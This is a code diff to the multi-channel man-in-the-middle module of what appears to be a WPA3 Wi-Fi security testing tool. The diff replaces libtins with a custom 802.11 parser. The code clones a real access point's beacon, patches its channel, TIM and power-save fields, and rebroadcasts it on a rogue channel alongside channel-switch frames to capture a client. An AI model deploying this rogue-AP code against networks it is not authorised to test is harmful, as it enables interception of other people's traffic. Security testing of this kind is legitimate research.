@@ -1,17 +1,68 @@
 #include "attacks/mc_mitm/mc_mitm.h"
+#include <algorithm>
 #include <chrono>
-#include <tins/tins.h>
 #include <utility>
 #include "attacks/DoS_hard/dos_helpers.h"
 #include "attacks/DoS_soft/channel_switch/channel_switch.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "logger/error_log.h"
 #include "logger/log.h"
+#include "net_parser/byte_order.h"
+#include "net_parser/dot11/ie.h"
+#include "net_parser/dot11/mgmt.h"
+#include "net_parser/radiotap_defs.h"
 #include "scan/active/scan_AP.h"
 #include "system/hw_capabilities.h"
 namespace wpa3_tester {
 using namespace std;
 using namespace chrono;
+
+namespace {
+
+void patch_tim_bitmap(frame_raw_t &frame) {
+	if(frame.size() < sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed)) return;
+	for(size_t i = sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed);
+		i + dot11::IE_HDR_SIZE <= frame.size();) {
+		const uint8_t tag = frame[i];
+		const uint8_t len = frame[i + 1];
+		if(tag == static_cast<uint8_t>(dot11::IE_TIM) && len >= 4) {
+			fill(frame.begin() + static_cast<ptrdiff_t>(i + dot11::IE_HDR_SIZE + 3),
+				frame.begin() + static_cast<ptrdiff_t>(i + dot11::IE_HDR_SIZE + len),
+				uint8_t{0xFF});
+		}
+		if(i + dot11::IE_HDR_SIZE + len > frame.size()) break;
+		i += dot11::IE_HDR_SIZE + len;
+	}
+}
+
+// Clear APSD/U-APSD bits on a raw 802.11 beacon frame.
+void patch_apsd(frame_raw_t &frame) {
+	if(frame.size() < sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed)) return;
+	const size_t caps_off = sizeof(dot11::MgmtHdr) + offsetof(dot11::BeaconFixed, capabilities);
+	const uint16_t caps = byte_order::load_le<uint16_t>(frame, caps_off);
+	byte_order::store_le<uint16_t>(frame, caps_off,
+		static_cast<uint16_t>(caps & ~static_cast<uint16_t>(dot11::CAP_APSD)));
+	for(size_t i = sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed);
+		i + dot11::IE_HDR_SIZE <= frame.size();) {
+		const uint8_t tag = frame[i];
+		const uint8_t len = frame[i + 1];
+		if(i + dot11::IE_HDR_SIZE + len > frame.size()) break;
+		uint8_t *data = frame.data() + i + dot11::IE_HDR_SIZE;
+		if(tag == static_cast<uint8_t>(dot11::IE_QOS_CAPABILITY) && len >= 1) {
+			data[0] &= static_cast<uint8_t>(~dot11::QOS_INFO_UAPSD_AC_MASK);
+		} else if(tag == static_cast<uint8_t>(dot11::IE_VENDOR_SPECIFIC) && len >= dot11::WME_MIN_LEN) {
+			if(std::equal(dot11::WME_OUI_TYPE.begin(), dot11::WME_OUI_TYPE.end(), data) &&
+				data[4] == dot11::WME_SUBTYPE_PARAM) {
+				data[dot11::WME_QOS_INFO_OFF] &=
+					static_cast<uint8_t>(~(dot11::QOS_INFO_UAPSD_AC_MASK | 0x80u));
+			}
+		}
+		i += dot11::IE_HDR_SIZE + len;
+	}
+}
+
+}
+
 McMitm::McMitm(ActorPtr rogue_sta, ActorPtr rogue_ap, const ActorPtr &sta, ActorPtr ap,
 	const optional<filesystem::path> &run_folder, const bool only_to_mitm):
 	rogue_sta(std::move(rogue_sta)),
@@ -42,28 +93,27 @@ void McMitm::setup_real_AP_RSN_frames(int beacon_timeout_sec) {
 	if(beacon_raw_.empty())
 		throw run_err("No beacon received of network \"{}\".",
 			ap.get(SK::ssid));
-	{
-		Tins::RadioTap rt(beacon_raw_.data(), beacon_raw_.size());
-		auto *b = rt.find_pdu<Tins::Dot11Beacon>();
-		if(!b) throw run_err("RSN_scan: frame is not a beacon");
-		beacon = std::unique_ptr<Tins::Dot11Beacon>(b->clone());
-	}
+	const bool has_rt = beacon_raw_.size() >= radiotap::RT_HDR_SIZE &&
+		beacon_raw_[0] == radiotap::VERSION;
+	const uint16_t rt_len = has_rt ? radiotap::get_rt_len(beacon_raw_) : 0;
+	if(has_rt && (rt_len < radiotap::RT_HDR_SIZE || rt_len > beacon_raw_.size()))
+		throw run_err("RSN_scan: invalid RadioTap header");
+	const size_t hdr_off = has_rt ? rt_len : 0;
+	if(beacon_raw_.size() < hdr_off + sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed))
+		throw run_err("RSN_scan: frame too short for beacon");
+	const auto *bh = reinterpret_cast<const dot11::MgmtHdr *>(beacon_raw_.data() + hdr_off);
+	if(bh->type() != dot11::TYPE_MGMT || bh->subtype() != dot11::MGMT_BEACON)
+		throw run_err("RSN_scan: frame is not a beacon");
+	beacon.assign(beacon_raw_.begin() + static_cast<ptrdiff_t>(hdr_off), beacon_raw_.end());
 	log(LogLevel::INFO,
 		"Monitor mode: using {} on real channel and {} on rogue channel.",
 		rogue_sta.get(SK::iface),
 		rogue_ap.get(SK::iface));
 	// get a probe response for fast replying
-	if(auto *ch_ie = beacon->search_option(Tins::Dot11ManagementFrame::DS_SET))
-		const_cast<uint8_t *>(ch_ie->data_ptr())[0] = netconfig.rogue_channel.ch_num;
+	patch_ds_param_in_frame(beacon, netconfig.rogue_channel.ch_num);
 	probe_resp = beacon_to_probe_resp(beacon_raw_, netconfig.rogue_channel);
-	if(auto *tim_ie = beacon->search_option(Tins::Dot11ManagementFrame::TIM)) {
-		vector tim(tim_ie->data_ptr(), tim_ie->data_ptr() + tim_ie->data_size());
-		if(tim.size() >= 4)
-			fill(tim.begin() + 3, tim.end(), 0xFF);
-		beacon->remove_option(Tins::Dot11ManagementFrame::TIM);
-		beacon->add_option({Tins::Dot11ManagementFrame::TIM, static_cast<uint32_t>(tim.size()), tim.data()});
-	}
-	patch_apsd(*beacon);
+	patch_tim_bitmap(beacon);
+	patch_apsd(beacon);
 	log(LogLevel::INFO, "Target network {} detected on channel {}", ap.get(SK::mac), netconfig.real_channel.ch_num);
 }
 const string nic_client_ap = AP_IFACE_PREFIX + "client_ack";
@@ -96,7 +146,7 @@ void McMitm::run(RunStatus &rs, const int timeout_sec) {
 	rs.start_observers(ObserverRunPolicy::SKIP);
 	auto next_beacon = steady_clock::now();
 	const auto start_time = steady_clock::now();
-	const uint64_t beacon_ts0 = beacon->timestamp();
+	const uint64_t beacon_ts0 = dot11::get_beacon_timestamp(beacon);
 	csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, &beacon_raw_, sta.get(SK::mac));
 	csa_ap_tsf0 = beacon_ts0;
 	csa_capture_time = start_time;
@@ -123,9 +173,9 @@ void McMitm::run(RunStatus &rs, const int timeout_sec) {
 			while(auto recv_res = sock_rogue->recv()) handle_rx_rogue_chan(recv_res.raw);
 		}
 		if(next_beacon <= steady_clock::now()) {
-			beacon->timestamp(beacon_ts0 + static_cast<uint64_t>(
+			dot11::set_beacon_timestamp(beacon, beacon_ts0 + static_cast<uint64_t>(
 				duration_cast<microseconds>(steady_clock::now() - start_time).count()));
-			send_to_rogue(*beacon);
+			send_to_rogue(beacon);
 			const bool client_associated = client_state.get_state() >= ClientState::GotMitm;
 			if(!client_associated) {
 				const bool custom = hooks && hooks->send_periodic_beacon(*this);
